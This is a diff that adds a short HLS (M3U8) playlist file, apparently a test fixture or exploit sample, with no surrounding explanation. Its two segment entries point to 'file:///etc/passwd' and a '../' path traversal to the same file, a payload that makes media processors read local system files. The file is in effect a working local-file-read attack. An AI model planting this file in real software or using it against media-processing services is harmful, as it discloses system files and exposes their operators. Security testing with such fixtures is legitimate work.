@@ -1,0 +1,8 @@
+#EXTM3U
+#EXT-X-TARGETDURATION:1
+#EXT-X-PLAYLIST-TYPE:VOD
+#EXTINF:1.0,
+file:///etc/passwd
+#EXTINF:1.0,
+../../../../../../etc/passwd
+#EXT-X-ENDLIST
